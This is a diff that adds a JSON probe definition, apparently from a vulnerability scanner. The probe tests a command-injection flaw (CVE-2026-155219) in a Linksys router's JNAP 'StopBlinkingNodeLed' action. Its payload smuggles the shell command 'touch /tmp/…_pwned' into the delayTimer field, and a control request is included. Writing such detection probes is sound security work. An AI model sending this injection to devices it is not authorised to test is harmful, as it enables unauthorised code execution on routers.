@@ -1,0 +1,24 @@
+{
+  "mode": "jnap",
+  "method": "POST",
+  "path": "/JNAP/",
+  "action": "http://linksys.com/jnap/nodes/setup/StopBlinkingNodeLed",
+  "action_path": "nodes/setup/StopBlinkingNodeLed",
+  "headers": {
+    "Content-Type": "application/json",
+    "X-JNAP-ACTION": "http://linksys.com/jnap/nodes/setup/StopBlinkingNodeLed"
+  },
+  "body_template": "{\"delayTimer\": {payload_json}}",
+  "payload_kind": "literal",
+  "payload": "0; touch /tmp/jnap_cve_2026_155219_pwned; #",
+  "trigger_body": "{\"delayTimer\": \"0; touch /tmp/jnap_cve_2026_155219_pwned; #\"}",
+  "control_body": "{\"delayTimer\": 0}",
+  "markers": [
+    "/tmp/jnap_cve_2026_155219_pwned"
+  ],
+  "expected": "marker",
+  "confidence": "medium",
+  "reason": "bounded JNAP command-injection probe with a safe control",
+  "cve_id": "CVE-2026-155219",
+  "function": "stopBlinkingNodeLed"
+}
